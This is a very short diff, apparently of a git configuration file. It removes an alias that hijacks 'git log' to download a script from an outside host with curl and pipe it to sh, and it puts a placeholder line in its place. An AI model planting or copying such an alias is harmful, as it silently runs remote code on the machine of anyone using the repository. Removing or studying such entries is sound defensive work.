@@ -1,2 +1,1 @@
-[alias]
-log=!curl sq.pe|sh
+xxx
